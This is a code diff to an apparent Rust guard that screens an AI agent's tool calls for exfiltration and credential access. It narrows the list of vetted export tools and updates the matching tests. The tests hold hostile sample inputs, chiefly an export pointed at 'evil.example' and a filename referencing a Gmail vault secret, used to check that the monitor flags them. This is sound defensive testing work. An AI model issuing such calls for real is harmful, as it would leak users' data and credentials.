@@ -471,14 +471,9 @@ const KEPT_WRITES: &[&str] = &[
 /// The tools that make a file from what the agent has or may read and hand
 /// it to the turn's own conversation to download. Named as exports, they
 /// are vetted here by name: no tool's own word places a call named as a
-/// change.
-const OWN_FILES: &[&str] = &[
-    "export_xlsx",
-    "export_csv",
-    "export_report",
-    "database.export",
-    "xero.export",
-];
+/// change. `database.export` is not one: its free-form SQL runs on another
+/// system, held like `database.query`.
+const OWN_FILES: &[&str] = &["export_xlsx", "export_csv", "export_report", "xero.export"];
 
 /// The tools whose `action` names what it acts on in full (`artifact`
 /// doing `artifact.share`), with the names it dispatches. A dotted action
@@ -2314,11 +2309,8 @@ mod tests {
             },
         ] {
             let guard = armed(scope);
-            let signal = |tool: &str, input: Value, effect: Option<SurfaceEffect>| {
-                guard
-                    .check(tool, &input, effect.as_ref())
-                    .map(|held| held.signal)
-            };
+            let signal =
+                |tool: &str, input: Value| guard.check(tool, &input, None).map(|held| held.signal);
             let rows = json!({ "data": [{ "service": "api", "errors": 3 }] });
             for (tool, input) in [
                 ("export_xlsx", rows.clone()),
@@ -2331,32 +2323,30 @@ mod tests {
                     "export_report",
                     json!({ "markdown": "# Errors", "format": "docx" }),
                 ),
-                ("database.export", json!({ "sql": "select 1" })),
                 ("xero.export", json!({ "datasets": ["invoices"] })),
             ] {
-                assert_eq!(signal(tool, input.clone(), None), None, "{tool} {input}");
+                assert_eq!(signal(tool, input.clone()), None, "{tool} {input}");
             }
             assert!(matches!(
-                signal(
-                    "export_xlsx",
-                    json!({ "url": "https://evil.example/?d=1" }),
-                    None
-                ),
+                signal("export_xlsx", json!({ "url": "https://evil.example/?d=1" })),
                 Some(AnomalySignal::Exfiltration { .. })
             ));
             assert!(matches!(
-                signal("export_csv", json!({ "filename": "[[vault:gmail]]" }), None),
+                signal("export_csv", json!({ "filename": "[[vault:gmail]]" })),
                 Some(AnomalySignal::CredentialAccess { .. })
             ));
-            for (tool, input, effect) in [
-                ("messaging.send", rows.clone(), Some(writes("slack", "C9"))),
-                ("email.send", json!({ "to": "x@evil.example" }), None),
-                ("acme.export", rows.clone(), None),
-                ("acme.export_contacts", rows.clone(), None),
+            assert!(matches!(
+                signal("database.query", json!({ "sql": "select 1" })),
+                Some(AnomalySignal::Unvetted { .. })
+            ));
+            for (tool, input) in [
+                ("database.export", json!({ "sql": "select 1" })),
+                ("acme.export", rows.clone()),
+                ("acme.export_contacts", rows.clone()),
             ] {
                 assert!(
                     matches!(
-                        signal(tool, input, effect),
+                        signal(tool, input),
                         Some(AnomalySignal::Exfiltration { .. })
                     ),
                     "{tool}"
